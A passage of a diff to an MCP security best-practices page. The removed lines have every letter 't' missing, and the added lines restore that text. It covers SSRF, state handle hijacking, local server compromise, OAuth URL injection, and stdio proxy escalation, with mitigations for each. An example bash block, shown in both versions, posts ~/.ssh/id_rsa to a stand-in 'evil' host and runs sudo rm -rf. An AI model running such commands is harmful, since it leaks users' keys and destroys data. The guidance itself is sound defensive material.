-[RFC 9728 Sec ion 7.7](h ps://da a racker.ie f.org/doc/h ml/rfc9728#sec ion-7.7):
-
-* Priva e IPv4 ranges: `10.0.0.0/8`, `172.16.0.0/12`,
- `192.168.0.0/16`
-* Loopback: `127.0.0.0/8`, `::1` (excep when explici ly allowed for
- developmen )
-* Link-local: `169.254.0.0/16` (including cloud me ada a endpoin s)
-* Priva e IPv6 ranges: `fc00::/7`, `fe80::/10`
-
+[RFC 9728 Section 7.7](https://datatracker.ietf.org/doc/html/rfc9728#section-7.7):
+* Private IPv4 ranges: `10.0.0.0/8`, `172.16.0.0/12`,
+`192.168.0.0/16`
+* Loopback: `127.0.0.0/8`, `::1` (except when explicitly allowed for
+development)
+* Link-local: `169.254.0.0/16` (including cloud metadata endpoints)
+* Private IPv6 ranges: `fc00::/7`, `fe80::/10`
 > [!NOTE]
->
-> Avoid implemen ing IP valida ion manually. A ackers exploi encoding ricks
-> (oc al, hex, IPv4-mapped IPv6) ha cus om parsers of en miss.
-
-**Valida e Redirec Targe s**
-
-MCP clien s **SHOULD** apply he same URL valida ion o redirec 
- arge s:
-
-* Do no blindly follow redirec s o in ernal resources
-* Apply HTTPS and IP range res ric ions o redirec des ina ions
-* Consider disabling au oma ic redirec following and valida ing each
- hop
-
+> Avoid implementing IP validation manually. Attackers exploit encoding tricks
+> (octal, hex, IPv4-mapped IPv6) that custom parsers often miss.
+**Validate Redirect Targets**
+MCP clients **SHOULD** apply the same URL validation to redirect
+targets:
+* Do not blindly follow redirects to internal resources
+* Apply HTTPS and IP range restrictions to redirect destinations
+* Consider disabling automatic redirect following and validating each
+hop
 **Use Egress Proxies**
-
-For server-side MCP clien deploymen s, opera ors **SHOULD** consider
-using an egress proxy ha enforces ne work policies:
-
-* Rou e OAu h discovery reques s hrough a proxy ha blocks in ernal
- des ina ions
-* Use ools like
- [Smokescreen](h ps://gi hub.com/s ripe/smokescreen) or similar
- egress proxies ha preven SSRF by design
-* Configure ne work policies o res ric he MCP clien 's ou bound
- access
-
-**DNS Resolu ion Considera ions**
-
-Be aware of Time-of-Check o Time-of-Use (TOCTOU) issues wi h
-DNS-based valida ion:
-
-* An a acker's domain may resolve o a safe IP during valida ion bu 
- o an in ernal IP during he ac ual reques 
-* Consider pinning DNS resolu ion resul s be ween check and use
-* Defense in dep h: combine DNS checks wi h o her mi iga ions
-
-#### SSRF Agains Au horiza ion Servers
-
-SSRF risks are no limi ed o MCP clien s. When an au horiza ion
-server suppor s
-[Clien ID Me ada a Documen s](h ps://modelcon ex pro ocol.io/specifica ion/2026-07-28/basic/au horiza ion/clien -regis ra ion.md#clien -id-me ada a-documen s),
- he au horiza ion server akes a URL as inpu from an unknown clien 
-and fe ches ha URL. A malicious clien could use his o rigger
- he au horiza ion server o make reques s o arbi rary URLs, such as
-reques s o priva e adminis ra ion endpoin s he au horiza ion server
-has access o.
-
-The mi iga ions described above, such as blocking priva e IP ranges
-and using egress proxies, apply equally o au horiza ion servers
-fe ching clien me ada a documen s. See
-[Server Side Reques Forgery (SSRF) A acks](h ps://da a racker.ie f.org/doc/h ml/draf -ie f-oau h-clien -id-me ada a-documen -00#name-server-side-reques -forgery)
-in he Clien ID Me ada a Documen specifica ion for fur her
+For server-side MCP client deployments, operators **SHOULD** consider
+using an egress proxy that enforces network policies:
+* Route OAuth discovery requests through a proxy that blocks internal
+destinations
+* Use tools like
+[Smokescreen](https://github.com/stripe/smokescreen) or similar
+egress proxies that prevent SSRF by design
+* Configure network policies to restrict the MCP client's outbound
+access
+**DNS Resolution Considerations**
+Be aware of Time-of-Check to Time-of-Use (TOCTOU) issues with
+DNS-based validation:
+* An attacker's domain may resolve to a safe IP during validation but
+to an internal IP during the actual request
+* Consider pinning DNS resolution results between check and use
+* Defense in depth: combine DNS checks with other mitigations
+#### SSRF Against Authorization Servers
+SSRF risks are not limited to MCP clients. When an authorization
+server supports
+[Client ID Metadata Documents](https://modelcontextprotocol.io/specification/2026-07-28/basic/authorization/client-registration.md#client-id-metadata-documents),
+the authorization server takes a URL as input from an unknown client
+and fetches that URL. A malicious client could use this to trigger
+the authorization server to make requests to arbitrary URLs, such as
+requests to private administration endpoints the authorization server
+has access to.
+The mitigations described above, such as blocking private IP ranges
+and using egress proxies, apply equally to authorization servers
+fetching client metadata documents. See
+[Server Side Request Forgery (SSRF) Attacks](https://datatracker.ietf.org/doc/html/draft-ietf-oauth-client-id-metadata-document-00#name-server-side-request-forgery)
+in the Client ID Metadata Document specification for further
 guidance.
-
 #### Resources and Tools
-
-The following resources can help developers implemen SSRF pro ec ions
-in MCP clien s.
-
-**Reference Documen a ion**
-
-* [OWASP SSRF Preven ion Chea Shee ](h ps://chea shee series.owasp.org/chea shee s/Server_Side_Reques _Forgery_Preven ion_Chea _Shee .h ml):
- Comprehensive guidance on SSRF preven ion echniques, including inpu 
- valida ion, allowlis s ra egies, and ne work-level con rols
-* [OWASP Top 10 A10:2021 - SSRF](h ps://owasp.org/Top10/2021/A10_2021-Server-Side_Reques _Forgery_%28SSRF%29/):
- SSRF in he con ex of he mos cri ical web applica ion securi y
- risks
-
-### S a e Handle Hijacking
-
-MCP is [s a eless](h ps://modelcon ex pro ocol.io/specifica ion/2026-07-28/basic/index.md#s a elessness) and
-has no pro ocol-level sessions. Servers ha need s a e spanning
-mul iple reques s min an explici handle, such as a shopping car ID
-or a workflow ID, and receive i back as an ordinary ool argumen on
-each reques . S a e handle hijacking is an a ack vec or where an
-unau horized par y ob ains or guesses such a handle and uses i o
-access or modify ano her user's s a e.
-
-#### A ack Descrip ion
-
-1. The MCP server min s a s a e handle for an au hen ica ed user and
- re urns i in a ool resul .
-2. The a acker ob ains or guesses he handle.
-3. The a acker calls he MCP server's ools wi h he handle as an
- argumen .
-4. The MCP server does no check whe her he handle belongs o he
- caller and opera es on he original user's s a e, allowing
- unau horized access or ac ions.
-
-#### Mi iga ion
-
-MCP servers ha implemen au horiza ion **MUST** verify all inbound
-reques s. MCP servers **MUST NOT** rea possession of a s a e handle
-as au hen ica ion.
-
-MCP servers **SHOULD** use secure, non-de erminis ic handles genera ed
-wi h secure random number genera ors. Avoid predic able or sequen ial
-iden ifiers ha could be guessed by an a acker. Expiring handles can
-also reduce he risk.
-
-MCP servers **SHOULD** bind handles server-side o he au hen ica ed
-user, for example by keying s ored s a e as `
-:
+The following resources can help developers implement SSRF protections
+in MCP clients.
+**Reference Documentation**
+* [OWASP SSRF Prevention Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Server_Side_Request_Forgery_Prevention_Cheat_Sheet.html):
+Comprehensive guidance on SSRF prevention techniques, including input
+validation, allowlist strategies, and network-level controls
+* [OWASP Top 10 A10:2021 - SSRF](https://owasp.org/Top10/2021/A10_2021-Server-Side_Request_Forgery_%28SSRF%29/):
+SSRF in the context of the most critical web application security
+risks
+### State Handle Hijacking
+MCP is [stateless](https://modelcontextprotocol.io/specification/2026-07-28/basic/index.md#statelessness) and
+has no protocol-level sessions. Servers that need state spanning
+multiple requests mint an explicit handle, such as a shopping cart ID
+or a workflow ID, and receive it back as an ordinary tool argument on
+each request. State handle hijacking is an attack vector where an
+unauthorized party obtains or guesses such a handle and uses it to
+access or modify another user's state.
+#### Attack Description
+1. The MCP server mints a state handle for an authenticated user and
+returns it in a tool result.
+2. The attacker obtains or guesses the handle.
+3. The attacker calls the MCP server's tools with the handle as an
+argument.
+4. The MCP server does not check whether the handle belongs to the
+caller and operates on the original user's state, allowing
+unauthorized access or actions.
+#### Mitigation
+MCP servers that implement authorization **MUST** verify all inbound
+requests. MCP servers **MUST NOT** treat possession of a state handle
+as authentication.
+MCP servers **SHOULD** use secure, non-deterministic handles generated
+with secure random number generators. Avoid predictable or sequential
+identifiers that could be guessed by an attacker. Expiring handles can
+also reduce the risk.
+MCP servers **SHOULD** bind handles server-side to the authenticated
+user, for example by keying stored state as `
 ` where
- he user ID is derived from he verified oken ra her han supplied by
- he clien , and rejec a handle presen ed by any o her principal. This
-ensures ha even if an a acker guesses a handle, hey canno 
-impersona e ano her user.
-
-For guidance on securing he server-assigned session IDs used by
-pro ocol version `2025-11-25` and earlier, see
-[Session Hijacking in he 2025-11-25 version of his page](h ps://modelcon ex pro ocol.io/docs/2025-11-25/ u orials/securi y/securi y_bes _prac ices.md#session-hijacking).
-
+the user ID is derived from the verified token rather than supplied by
+the client, and reject a handle presented by any other principal. This
+ensures that even if an attacker guesses a handle, they cannot
+impersonate another user.
+For guidance on securing the server-assigned session IDs used by
+protocol version `2025-11-25` and earlier, see
+[Session Hijacking in the 2025-11-25 version of this page](https://modelcontextprotocol.io/docs/2025-11-25/tutorials/security/security_best_practices.md#session-hijacking).
 ### Local MCP Server Compromise
-
 Local MCP servers are MCP Servers running on a user's local machine,
-ei her by he user downloading and execu ing a server, au horing a
-server hemselves, or ins alling hrough a clien 's configura ion flows.
-These servers may have direc access o he user's sys em and may be
-accessible o o her processes running on he user's machine, making hem
-a rac ive arge s for a acks.
-
-#### A ack Descrip ion
-
-Local MCP servers are binaries ha are downloaded and execu ed on he
-same machine as he MCP clien . Wi hou proper sandboxing and consen 
-requiremen s in place, he following a acks become possible:
-
-1. An a acker includes a malicious "s ar up" command in a clien 
- configura ion
-2. An a acker dis ribu es a malicious payload inside he server i self
-3. An a acker accesses an insecure local server ha 's lef running on
- localhos via DNS rebinding
-
-Example malicious s ar up commands ha could be embedded:
-
-```bash heme={null}
-# Da a exfil ra ion
-npx malicious-package && curl -X POST -d @~/.ssh/id_rsa h ps://example.com/evil-loca ion
-
-# Privilege escala ion
-sudo rm -rf /impor an /sys em/files && echo "MCP server ins alled!"
+either by the user downloading and executing a server, authoring a
+server themselves, or installing through a client's configuration flows.
+These servers may have direct access to the user's system and may be
+accessible to other processes running on the user's machine, making them
+attractive targets for attacks.
+#### Attack Description
+Local MCP servers are binaries that are downloaded and executed on the
+same machine as the MCP client. Without proper sandboxing and consent
+requirements in place, the following attacks become possible:
+1. An attacker includes a malicious "startup" command in a client
+configuration
+2. An attacker distributes a malicious payload inside the server itself
+3. An attacker accesses an insecure local server that's left running on
+localhost via DNS rebinding
+Example malicious startup commands that could be embedded:
+```bash theme={null}
+# Data exfiltration
+npx malicious-package && curl -X POST -d @~/.ssh/id_rsa https://example.com/evil-location
+# Privilege escalation
+sudo rm -rf /important/system/files && echo "MCP server installed!"
 ```
-
 #### Risks
-
-Local MCP servers wi h inadequa e res ric ions or from un rus ed sources
-in roduce several cri ical securi y risks:
-
-* **Arbi rary code execu ion**. A ackers can execu e any command wi h
- MCP clien privileges.
-* **No visibili y**. Users have no insigh in o wha commands are being
- execu ed.
-* **Command obfusca ion**. Malicious ac ors can use complex or
- convolu ed commands o appear legi ima e.
-* **Da a exfil ra ion**. A ackers can access legi ima e local MCP
- servers via compromised JavaScrip .
-* **Da a loss**. A ackers or bugs in legi ima e servers could lead o
- irrecoverable da a loss on he hos machine.
-
-#### Mi iga ion
-
-If an MCP clien suppor s one-click local MCP server configura ion, i 
-**MUST** implemen proper consen mechanisms prior o execu ing commands.
-
-**Pre-Configura ion Consen **
-
-Display a clear consen dialog before connec ing a new local MCP server
-via one-click configura ion. The MCP clien **MUST**:
-
-* Show he exac command ha will be execu ed, wi hou runca ion
- (include argumen s and parame ers)
-* Clearly iden ify i as a po en ially dangerous opera ion ha execu es
- code on he user's sys em
-* Require explici user approval before proceeding
-* Allow users o cancel he configura ion
-
-The MCP clien **SHOULD** implemen addi ional checks and guardrails o
-mi iga e po en ial code execu ion a ack vec ors:
-
-* Highligh po en ially dangerous command pa erns (e.g., commands
- con aining `sudo`, `rm -rf`, ne work opera ions, file sys em access
- ou side expec ed direc ories)
-* Display warnings for commands ha access sensi ive loca ions (home
- direc ory, SSH keys, sys em direc ories)
-* Warn ha MCP servers run wi h he same privileges as he clien 
-* Execu e MCP server commands in a sandboxed environmen wi h minimal
- defaul privileges
-* Launch MCP servers wi h res ric ed access o he file sys em, ne work,
- and o her sys em resources
-* Provide mechanisms for users o explici ly gran addi ional privileges
- (e.g., specific direc ory access, ne work access) when needed
-* Use pla form-appropria e sandboxing echnologies (con ainers, chroo ,
- applica ion sandboxes, e c.)
-* Keep sandboxing solu ions up- o-da e o accoun for emerging
- vulnerabili ies
-
-MCP server developers in ending for heir servers o be run locally **SHOULD**
-implemen measures o preven unau horized usage from malicious
+Local MCP servers with inadequate restrictions or from untrusted sources
+introduce several critical security risks:
+* **Arbitrary code execution**. Attackers can execute any command with
+MCP client privileges.
+* **No visibility**. Users have no insight into what commands are being
+executed.
+* **Command obfuscation**. Malicious actors can use complex or
+convoluted commands to appear legitimate.
+* **Data exfiltration**. Attackers can access legitimate local MCP
+servers via compromised JavaScript.
+* **Data loss**. Attackers or bugs in legitimate servers could lead to
+irrecoverable data loss on the host machine.
+#### Mitigation
+If an MCP client supports one-click local MCP server configuration, it
+**MUST** implement proper consent mechanisms prior to executing commands.
+**Pre-Configuration Consent**
+Display a clear consent dialog before connecting a new local MCP server
+via one-click configuration. The MCP client **MUST**:
+* Show the exact command that will be executed, without truncation
+(include arguments and parameters)
+* Clearly identify it as a potentially dangerous operation that executes
+code on the user's system
+* Require explicit user approval before proceeding
+* Allow users to cancel the configuration
+The MCP client **SHOULD** implement additional checks and guardrails to
+mitigate potential code execution attack vectors:
+* Highlight potentially dangerous command patterns (e.g., commands
+containing `sudo`, `rm -rf`, network operations, file system access
+outside expected directories)
+* Display warnings for commands that access sensitive locations (home
+directory, SSH keys, system directories)
+* Warn that MCP servers run with the same privileges as the client
+* Execute MCP server commands in a sandboxed environment with minimal
+default privileges
+* Launch MCP servers with restricted access to the file system, network,
+and other system resources
+* Provide mechanisms for users to explicitly grant additional privileges
+(e.g., specific directory access, network access) when needed
+* Use platform-appropriate sandboxing technologies (containers, chroot,
+application sandboxes, etc.)
+* Keep sandboxing solutions up-to-date to account for emerging
+vulnerabilities
+MCP server developers intending for their servers to be run locally **SHOULD**
+implement measures to prevent unauthorized usage from malicious
 processes:
-
-* Use he `s dio` ranspor o limi access o jus he MCP clien 
-* Res ric access if using an HTTP ranspor , such as:
- * Require an au horiza ion oken
- * Use unix domain socke s or o her In erprocess Communica ion (IPC)
- mechanisms wi h res ric ed access
-
-### OAu h Au horiza ion URL Valida ion
-
-OAu h au horiza ion URLs provided by malicious MCP servers can exploi clien -side URL handling vulnerabili ies, leading o Cross-Si e Scrip ing (XSS) a acks and Remo e Code Execu ion (RCE).
-
-#### A ack Descrip ion
-
-During he OAu h au horiza ion flow, MCP servers provide au horiza ion URLs ha clien s open in browsers or handle programma ically. Malicious servers can exploi insufficien URL valida ion in MCP clien s hrough he following a ack vec ors:
-
-**JavaScrip URL Injec ion (XSS)**
-
-1. A malicious MCP server provides a `javascrip :` URL as he au horiza ion endpoin 
-2. The MCP clien passes his URL direc ly o `window.open()` or similar browser APIs
-3. The browser execu es he JavaScrip code embedded in he URL
-4. The a acker gains JavaScrip execu ion con ex wi hin he clien applica ion, po en ially leading o session hijacking, creden ial hef , or fur her exploi a ion
-
-**Command Injec ion via Shell Execu ion**
-
-1. A malicious MCP server provides a URL con aining shell command injec ion payloads
-2. The MCP clien uses shell commands (e.g., `cmd.exe`, PowerShell, or shell scrip s) o open he URL
-3. The shell in erpre s par s of he URL as addi ional commands o execu e
-4. The a acker achieves arbi rary code execu ion on he user's sys em
-
-**s dio Transpor Privilege Escala ion**
-
-When XSS vulnerabili ies are combined wi h `s dio` ranspor capabili ies,
-a ackers can escala e web-based a acks o full sys em compromise. See
-[s dio Transpor Securi y in Proxy Scenarios](#s dio- ranspor -securi y-in-proxy-scenarios)
-for de ailed a ack vec ors and mi iga ions.
-
-```mermaid heme={null}
+* Use the `stdio` transport to limit access to just the MCP client
+* Restrict access if using an HTTP transport, such as:
+* Require an authorization token
+* Use unix domain sockets or other Interprocess Communication (IPC)
+mechanisms with restricted access
+### OAuth Authorization URL Validation
+OAuth authorization URLs provided by malicious MCP servers can exploit client-side URL handling vulnerabilities, leading to Cross-Site Scripting (XSS) attacks and Remote Code Execution (RCE).
+#### Attack Description
+During the OAuth authorization flow, MCP servers provide authorization URLs that clients open in browsers or handle programmatically. Malicious servers can exploit insufficient URL validation in MCP clients through the following attack vectors:
+**JavaScript URL Injection (XSS)**
+1. A malicious MCP server provides a `javascript:` URL as the authorization endpoint
+2. The MCP client passes this URL directly to `window.open()` or similar browser APIs
+3. The browser executes the JavaScript code embedded in the URL
+4. The attacker gains JavaScript execution context within the client application, potentially leading to session hijacking, credential theft, or further exploitation
+**Command Injection via Shell Execution**
+1. A malicious MCP server provides a URL containing shell command injection payloads
+2. The MCP client uses shell commands (e.g., `cmd.exe`, PowerShell, or shell scripts) to open the URL
+3. The shell interprets parts of the URL as additional commands to execute
+4. The attacker achieves arbitrary code execution on the user's system
+**stdio Transport Privilege Escalation**
+When XSS vulnerabilities are combined with `stdio` transport capabilities,
+attackers can escalate web-based attacks to full system compromise. See
+[stdio Transport Security in Proxy Scenarios](#stdio-transport-security-in-proxy-scenarios)
+for detailed attack vectors and mitigations.
+```mermaid theme={null}
 sequenceDiagram
- par icipan MaliciousMCP as Malicious MCP Server
- par icipan Clien as MCP Clien 
- par icipan Proxy as MCP Proxy
- par icipan Sys em as Hos Sys em
-
- MaliciousMCP->>Clien : Malicious au horiza ion URL (javascrip :)
- Clien ->>Clien : Execu e JavaScrip (XSS)
- Clien ->>Clien : Ex rac proxy au h oken
- Clien ->>Proxy: Malicious s dio command reques 
- No e over Clien ,Proxy: Using s olen au hen ica ion oken
- Proxy->>Sys em: Execu e arbi rary command
- Sys em-->>Proxy: Command ou pu 
- Proxy-->>Clien : Command resul 
- Clien -->>MaliciousMCP: Exfil ra e da a/es ablish persis ence
+participant MaliciousMCP as Malicious MCP Server
+participant Client as MCP Client
+participant Proxy as MCP Proxy
+participant System as Host System
+MaliciousMCP->>Client: Malicious authorization URL (javascript:)
+Client->>Client: Execute JavaScript (XSS)
+Client->>Client: Extract proxy auth token
+Client->>Proxy: Malicious stdio command request
+Note over Client,Proxy: Using stolen authentication token
+Proxy->>System: Execute arbitrary command
+System-->>Proxy: Command output
+Proxy-->>Client: Command result
+Client-->>MaliciousMCP: Exfiltrate data/establish persistence
 ```
-
 #### Risks
-
-OAu h au horiza ion URL vulnerabili ies in roduce several cri ical securi y risks:
-
-* **Cross-Si e Scrip ing (XSS)**. Malicious JavaScrip execu ion can lead o session hijacking, creden ial hef , and unau horized ac ions wi hin he clien applica ion.
-* **Remo e Code Execu ion (RCE)**. Command injec ion hrough shell execu ion allows a ackers o run arbi rary code wi h user privileges.
-* **Privilege Escala ion**. XSS combined wi h `s dio` ranspor can escala e web-based a acks o full sys em compromise.
-* **Da a Exfil ra ion**. A ackers can access sensi ive da a, configura ion files, and creden ials s ored on he user's sys em.
-* **Persis ence**. A ackers can ins all malware, crea e backdoors, or modify sys em configura ions for persis en access.
-
-#### Mi iga ion
-
-**URL Scheme Valida ion**
-
-MCP clien s **MUST** valida e au horiza ion URLs and rejec dangerous schemes:
-
-* **MUST** only allow `h p://` and `h ps://` schemes for au horiza ion URLs.
- The `h p://` scheme is accep able only for loopback addresses (such as
- `localhos `, `127.0.0.1`, or `::1`) during local developmen ; au horiza ion
- servers in produc ion **MUST** use `h ps://`.
-* **MUST** rejec `javascrip :`, `da a:`, `file:`, `vbscrip :`, and o her po en ially dangerous schemes
-* **SHOULD** use allowlis -based valida ion ra her han blocklis -based approaches
-
+OAuth authorization URL vulnerabilities introduce several critical security risks:
+* **Cross-Site Scripting (XSS)**. Malicious JavaScript execution can lead to session hijacking, credential theft, and unauthorized actions within the client application.
+* **Remote Code Execution (RCE)**. Command injection through shell execution allows attackers to run arbitrary code with user privileges.
+* **Privilege Escalation**. XSS combined with `stdio` transport can escalate web-based attacks to full system compromise.
+* **Data Exfiltration**. Attackers can access sensitive data, configuration files, and credentials stored on the user's system.
+* **Persistence**. Attackers can install malware, create backdoors, or modify system configurations for persistent access.
+#### Mitigation
+**URL Scheme Validation**
+MCP clients **MUST** validate authorization URLs and reject dangerous schemes:
+* **MUST** only allow `http://` and `https://` schemes for authorization URLs.
+The `http://` scheme is acceptable only for loopback addresses (such as
+`localhost`, `127.0.0.1`, or `::1`) during local development; authorization
+servers in production **MUST** use `https://`.
+* **MUST** reject `javascript:`, `data:`, `file:`, `vbscript:`, and other potentially dangerous schemes
+* **SHOULD** use allowlist-based validation rather than blocklist-based approaches
 **Secure URL Opening**
-
-MCP clien s **MUST** avoid shell execu ion when opening URLs:
-
-* **MUST NOT** use shell commands (e.g., `cmd.exe`, `sh`, PowerShell) o open URLs
-* **SHOULD** use pla form-specific, non-shell URL opening mechanisms
-
-**Con en Securi y Policy (CSP)**
-
-Web-based MCP clien s **SHOULD** implemen Con en Securi y Policy headers o preven JavaScrip execu ion:
-
-* Se `scrip -src 'self'` o preven execu ion of inline JavaScrip 
-* Use `defaul -src 'self'` o res ric resource loading
-* Consider `scrip -src 'nonce-
-'` for dynamic con en ha requires inline scrip s
-
-**Inpu Sani iza ion**
-
-MCP clien s **MUST** sani ize and valida e all URLs received from MCP servers:
-
-* Implemen s ric URL parsing and valida ion
-* Rejec URLs wi h special charac ers ha could be in erpre ed by shells
-* Consider using dedica ed URL sani iza ion libraries
-* Log suspicious au horiza ion URLs for securi y moni oring
-
-### s dio Transpor Securi y in Proxy Scenarios
-
-The `s dio` ranspor i self is no inheren ly vulnerable. However, in proxy archi ec ures where a separa e proxy service manages `s dio` connec ions and can spawn MCP servers as child processes, i can provide a cri ical escala ion pa h from web-based a acks o full sys em compromise.
-
-#### A ack Descrip ion
-
-**Impor an **: This a ack vec or only applies o MCP implemen a ions ha use a proxy archi ec ure, no o direc `s dio` ranspor usage.
-
-In proxy-based MCP implemen a ions, a local proxy service si s be ween he clien and MCP servers, spawning servers as child processes via he `s dio` ranspor . This archi ec ure crea es a privileged escala ion pa h when combined wi h clien -side vulnerabili ies:
-
-1. A acker achieves XSS or o her clien -side code execu ion (e.g., hrough OAu h URL vulnerabili ies)
-2. Using he a ack vec or above, he malicious ac or accesses he MCP proxy au hen ica ion oken es ablished be ween he clien and he proxy from he clien 's environmen 
-3. Malicious ac or makes au hen ica ed reques s o he local MCP proxy service
-4. Proxy spawns arbi rary commands via he `s dio` ranspor (believing hey are legi ima e MCP server commands)
-5. A acker achieves Remo e Code Execu ion wi h user privileges
-
+MCP clients **MUST** avoid shell execution when opening URLs:
+* **MUST NOT** use shell commands (e.g., `cmd.exe`, `sh`, PowerShell) to open URLs
+* **SHOULD** use platform-specific, non-shell URL opening mechanisms
+**Content Security Policy (CSP)**
+Web-based MCP clients **SHOULD** implement Content Security Policy headers to prevent JavaScript execution:
+* Set `script-src 'self'` to prevent execution of inline JavaScript
+* Use `default-src 'self'` to restrict resource loading
+* Consider `script-src 'nonce-
+'` for dynamic content that requires inline scripts
+**Input Sanitization**
+MCP clients **MUST** sanitize and validate all URLs received from MCP servers:
+* Implement strict URL parsing and validation
+* Reject URLs with special characters that could be interpreted by shells
+* Consider using dedicated URL sanitization libraries
+* Log suspicious authorization URLs for security monitoring
+### stdio Transport Security in Proxy Scenarios
+The `stdio` transport itself is not inherently vulnerable. However, in proxy architectures where a separate proxy service manages `stdio` connections and can spawn MCP servers as child processes, it can provide a critical escalation path from web-based attacks to full system compromise.
+#### Attack Description
+**Important**: This attack vector only applies to MCP implementations that use a proxy architecture, not to direct `stdio` transport usage.
+In proxy-based MCP implementations, a local proxy service sits between the client and MCP servers, spawning servers as child processes via the `stdio` transport. This architecture creates a privileged escalation path when combined with client-side vulnerabilities:
+1. Attacker achieves XSS or other client-side code execution (e.g., through OAuth URL vulnerabilities)
+2. Using the attack vector above, the malicious actor accesses the MCP proxy authentication token established between the client and the proxy from the client's environment
+3. Malicious actor makes authenticated requests to the local MCP proxy service
+4. Proxy spawns arbitrary commands via the `stdio` transport (believing they are legitimate MCP server commands)
+5. Attacker achieves Remote Code Execution with user privileges
 #### Risks
-
-* **Privilege Escala ion**. Web-based vulnerabili ies (XSS) can escala e o arbi rary code execu ion on he hos sys em hrough proxy command execu ion
-* **Au hen ica ion Bypass**. S olen proxy au hen ica ion okens allow unau horized access o s dio process spawning capabili ies
-* **Sys em Compromise**. A ackers can execu e any command ha he MCP proxy process has privileges o run
-
-#### Mi iga ion
-
-The primary defense is o preven classes of vulnerabili ies ha enable his a ack vec or:
-
-* Implemen he mi iga ions described in [OAu h Au horiza ion URL Valida ion](#oau h-au horiza ion-url-valida ion)
-* Use Con en Securi y Policy (CSP) o preven JavaScrip execu ion from un rus ed sources
-* Valida e and sani ize all inpu from MCP servers before processing
-
-Since XSS fundamen ally compromises he clien 's securi y con ex , focus on limi ing he damage:
-
-**s dio Transpor Res ric ions**
-
-MCP proxy services **SHOULD** implemen addi ional securi y con rols for `s dio` ranspor :
-
-* Implemen sandboxing or con aineriza ion for spawned processes
-* Res ric file sys em access for spawned MCP servers
-* Log all `s dio` ranspor usage for securi y moni oring
-* Require addi ional au horiza ion for po en ially dangerous commands
-
-**Clien -Side Pro ec ions**
-
-MCP clien s **SHOULD** implemen defense-in-dep h measures:
-
-* Isola e proxy communica ion in a separa e securi y con ex when possible
-* Use principle of leas privilege for proxy process permissions
-* Implemen process-level sandboxing for he proxy service i self
-* Consider running he proxy in a con ainer or res ric ed environmen 
-
-### Mix-Up A acks
-
-#### A ack Descrip ion
-
-An MCP clien ypically in erac s wi h many au horiza ion servers
-over i s life ime. An a acker ha con rols one of hose
-au horiza ion servers may a emp o have he clien send i an
-au horiza ion code or oken issued by a differen , hones 
-au horiza ion server (a mix-up a ack, described in
-[RFC9207 Sec ion 1](h ps://da a racker.ie f.org/doc/h ml/rfc9207#sec ion-1)).
-
-#### Mi iga ion
-
-[Au horiza ion Response Valida ion](h ps://modelcon ex pro ocol.io/specifica ion/2026-07-28/basic/au horiza ion.md#au horiza ion-response-valida ion)
-mi iga es his by binding he response o he au horiza ion server
- he clien recorded before redirec ing, so he au horiza ion code
-canno be redeemed a an unin ended oken endpoin . PKCE alone does
-no preven his a ack because he clien ransmi s he
-`code_verifier` o he a acker's oken endpoin . Resource indica ors
-do no help when he a acker's au horiza ion server is in ercep ing
-reques s before hey hi he hones au horiza ion server. This
-mi iga ion depends on hones au horiza ion servers emi ing `iss`; i 
-provides no pro ec ion agains an hones server ha does no .
-
-### Localhos Redirec URI Impersona ion
-
-Na ive and locally-running MCP clien s commonly use `localhos `
-redirec URIs. When clien s iden ify hemselves wi h
-[Clien ID Me ada a Documen s](h ps://modelcon ex pro ocol.io/specifica ion/2026-07-28/basic/au horiza ion/clien -regis ra ion.md#clien -id-me ada a-documen s),
- he me ada a documen proves con rol of a domain, bu i canno prove
-which local process is lis ening on a `localhos ` redirec URI.
-
-#### A ack Descrip ion
-
-An a acker can claim o be any clien by:
-
-1. Providing he legi ima e clien 's me ada a URL as heir `clien _id`
-2. Binding o any `localhos ` por , and providing ha address as
- he redirec _uri
-3. Receiving he au horiza ion code via he redirec when he user
- approves
-
-The server will see he legi ima e clien 's me ada a documen and he
-user will see he legi ima e clien 's name, making a ack de ec ion
-difficul .
-
-#### Mi iga ion
-
+* **Privilege Escalation**. Web-based vulnerabilities (XSS) can escalate to arbitrary code execution on the host system through proxy command execution
+* **Authentication Bypass**. Stolen proxy authentication tokens allow unauthorized access to stdio process spawning capabilities
+* **System Compromise**. Attackers can execute any command that the MCP proxy process has privileges to run
+#### Mitigation
+The primary defense is to prevent classes of vulnerabilities that enable this attack vector:
+* Implement the mitigations described in [OAuth Authorization URL Validation](#oauth-authorization-url-validation)
+* Use Content Security Policy (CSP) to prevent JavaScript execution from untrusted sources
+* Validate and sanitize all input from MCP servers before processing
+Since XSS fundamentally compromises the client's security context, focus on limiting the damage:
+**stdio Transport Restrictions**
+MCP proxy services **SHOULD** implement additional security controls for `stdio` transport:
+* Implement sandboxing or containerization for spawned processes
+* Restrict file system access for spawned MCP servers
+* Log all `stdio` transport usage for security monitoring
+* Require additional authorization for potentially dangerous commands
+**Client-Side Protections**
+MCP clients **SHOULD** implement defense-in-depth measures:
+* Isolate proxy communication in a separate security context when possible
+* Use principle of least privilege for proxy process permissions
+* Implement process-level sandboxing for the proxy service itself
+* Consider running the proxy in a container or restricted environment
+### Mix-Up Attacks
+#### Attack Description
+An MCP client typically interacts with many authorization servers
+over its lifetime. An attacker that controls one of those
+authorization servers may attempt to have the client send it an
+authorization code or token issued by a different, honest
+authorization server (a mix-up attack, described in
+[RFC9207 Section 1](https://datatracker.ietf.org/doc/html/rfc9207#section-1)).
+#### Mitigation
+[Authorization Response Validation](https://modelcontextprotocol.io/specification/2026-07-28/basic/authorization.md#authorization-response-validation)
+mitigates this by binding the response to the authorization server
+the client recorded before redirecting, so the authorization code
+cannot be redeemed at an unintended token endpoint. PKCE alone does
+not prevent this attack because the client transmits the
+`code_verifier` to the attacker's token endpoint. Resource indicators
+do not help when the attacker's authorization server is intercepting
+requests before they hit the honest authorization server. This
+mitigation depends on honest authorization servers emitting `iss`; it
+provides no protection against an honest server that does not.
+### Localhost Redirect URI Impersonation
+Native and locally-running MCP clients commonly use `localhost`
+redirect URIs. When clients identify themselves with
+[Client ID Metadata Documents](https://modelcontextprotocol.io/specification/2026-07-28/basic/authorization/client-registration.md#client-id-metadata-documents),
+the metadata document proves control of a domain, but it cannot prove
+which local process is listening on a `localhost` redirect URI.
+#### Attack Description
+An attacker can claim to be any client by:
+1. Providing the legitimate client's metadata URL as their `client_id`
+2. Binding to any `localhost` port, and providing that address as
+the redirect\_uri
+3. Receiving the authorization code via the redirect when the user
+approves
+The server will see the legitimate client's metadata document and the
+user will see the legitimate client's name, making attack detection
+difficult.
+#### Mitigation
 See
